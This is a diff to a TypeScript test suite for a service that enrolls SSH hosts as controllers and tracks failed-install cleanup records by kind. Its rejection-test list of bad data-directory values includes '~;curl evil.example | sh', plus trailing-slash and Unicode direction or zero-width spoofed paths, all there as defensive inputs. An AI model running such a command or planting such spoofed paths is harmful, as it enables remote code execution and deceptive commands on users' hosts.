@@ -10,7 +10,6 @@ import {
   HostControllerService,
   type HostShell,
   type OfferedRelease,
-  type StandardHostRecord,
   type EnrolledHere,
   controllerToTakeBack,
   HostAlreadyHeldError,
@@ -70,8 +69,8 @@ let host: Host;
 let calls: string[];
 let options: Record<string, Record<string, unknown>>;
 let records: Map<string, HostControllerRecord>;
-/** Failed standard installs still being cleaned up, which `get` and `all` leave out. */
-let pendingRecords: Map<string, StandardHostRecord>;
+/** Failed installs still being cleaned up, by host, server and kind, which `get` and `all` leave out. */
+let pendingRecords: Map<string, HostControllerRecord>;
 /** How Switch's Devices list shows a controller, by id; null when it isn't the user's. */
 let listed: Map<string, 'online' | 'offline' | 'unknown' | 'revoked' | null>;
 /** Timed retries the service scheduled, fired by hand. */
@@ -209,13 +208,13 @@ function deps(): HostControllerDeps {
       get: async (sshHost, serverId) => records.get(`${sshHost}|${serverId}`) ?? null,
       set: async (record) => {
         const key = `${record.sshHost}|${record.serverId}`;
-        if (record.kind === 'standard' && record.cleanup) {
+        if (record.cleanup) {
           calls.push('record pending');
-          pendingRecords.set(key, record);
-          if (records.get(key)?.kind === 'standard') {
+          pendingRecords.set(`${key}|${record.kind}`, record);
+          if (records.get(key)?.kind === record.kind) {
             records.delete(key);
-            if (shadowed) records.set(key, shadowed);
-            shadowed = null;
+            if (record.kind === 'standard' && shadowed) records.set(key, shadowed);
+            if (record.kind === 'standard') shadowed = null;
           }
           return;
         }
@@ -225,7 +224,7 @@ function deps(): HostControllerDeps {
       delete: async (sshHost, serverId, kind) => {
         calls.push(`forget ${kind}`);
         const key = `${sshHost}|${serverId}`;
-        if (kind === 'standard' && pendingRecords.delete(key)) return;
+        if (pendingRecords.delete(`${key}|${kind}`)) return;
         if (kind === 'console' && shadowed && records.get(key)?.kind === 'standard') {
           shadowed = null;
           return;
@@ -426,9 +425,44 @@ describe('making an SSH host a machine', () => {
       'systemctl failed'
     );
     // Stopped before the revoke: an online device is never revoked on the host's word.
-    expect(calls.slice(-5)).toEqual(['start', 'stop', 'revoke', 'stop', 'forget console']);
+    expect(calls.slice(-6)).toEqual([
+      'start',
+      'stop',
+      'record pending',
+      'revoke',
+      'stop',
+      'forget console',
+    ]);
     expect(options.stop).toMatchObject({ turnOff: true, wipe: true });
     expect(records.size).toBe(0);
+    expect(pendingRecords.size).toBe(0);
+  });
+
+  it('keeps one that Switch still lists online after the stop, and revokes it once it is offline', async () => {
+    host.failStart = true;
+    listed.set('controller-7', 'online');
+    const service = new HostControllerService(deps());
+    await expect(service.enable(HOST, SERVER, WORKSPACE)).rejects.toThrow('systemctl failed');
+    expect(calls).not.toContain('revoke');
+    expect(records.size).toBe(0);
+    expect(pendingRecords.get(`${HOST}|${SERVER}|console`)?.cleanup).toMatchObject({
+      revoked: false,
+      hostCleaned: true,
+    });
+    // A new set-up would take its record's place before its device is revoked.
+    host.failStart = false;
+    await expect(service.enable(HOST, SERVER, WORKSPACE)).rejects.toThrow(
+      /isn’t removed from Switch yet/
+    );
+
+    listed.set('controller-7', 'offline');
+    const waiting = timers.filter((timer) => !timer.cancelled);
+    expect(waiting).toHaveLength(1);
+    waiting[0]!.cancelled = true;
+    waiting[0]!.task();
+    await new Promise((resolve) => setTimeout(resolve, 0));
+    expect(calls).toContain('revoke');
+    expect(pendingRecords.size).toBe(0);
   });
 
   it('refuses a host already set up for the server', async () => {
@@ -1344,7 +1378,7 @@ describe('a standard install that fails after enrolling, and whose clean-up fail
       },
     });
   }
-  const pending = () => pendingRecords.get(`${HOST}|${SERVER}`);
+  const pending = () => pendingRecords.get(`${HOST}|${SERVER}|standard`);
 
   it('keeps the record when the revoke fails, lets the fallback be the host’s controller, says so, and finishes at the next start', async () => {
     revokeOutcome = new Error('Switch is unreachable');
@@ -1812,6 +1846,12 @@ describe('taking back this Console’s own controller found on the host at setup
         '~;curl evil.example | sh',
         `/home/ada/.local/state/switch/agent-controller/console-${SERVER}`,
         `/home/ada/.local/state/switch/agent-controller/console-${SERVER}/../../..`,
+        // The base with a trailing slash: every workspace's controller.
+        `/home/ada/.local/state/switch/agent-controller/server-${SERVER}/`,
+        `/home/ada/.local/state/switch/agent-controller/console-${SERVER}/`,
+        // Direction and zero-width marks: the printed command reads other than it runs.
+        `/home/ada/.local/state/switch/agent-controller/server-${SERVER}/ws-1\u202e`,
+        `/home/ada/.local/state/switch/agent-controller/console-${SERVER}/ws\u200b-1`,
       ]) {
         host.enrolledHere = [found({ dataDir: folder })];
         calls = [];
